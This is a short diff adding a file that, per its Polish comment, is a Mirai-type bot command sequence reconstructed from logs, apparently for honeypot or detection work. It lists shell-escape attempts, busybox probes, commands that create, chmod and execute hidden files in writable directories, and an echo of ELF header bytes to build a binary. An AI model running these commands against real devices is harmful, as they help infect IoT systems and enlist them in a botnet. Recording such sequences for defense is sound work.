@@ -1,0 +1,14 @@
+# Sekwencja bota typu Mirai odtworzona z logów.
+enable
+system
+shell
+sh
+linuxshell
+ping; sh
+/bin/busybox HISILICON
+/bin/busybox cat /proc/self/exe || cat /proc/self/exe
+>/etc/.f && chmod 777 /etc/.f && /etc/.f && cd /etc/;
+>/var/tmp/.f && chmod 777 /var/tmp/.f && /var/tmp/.f && cd /var/tmp/;
+>/dev/shm/.f && chmod 777 /dev/shm/.f && /dev/shm/.f && cd /dev/shm/;
+ls -la /etc/.f
+echo -ne '\x7f\x45\x4c\x46' >> .d && /bin/busybox HISILICON
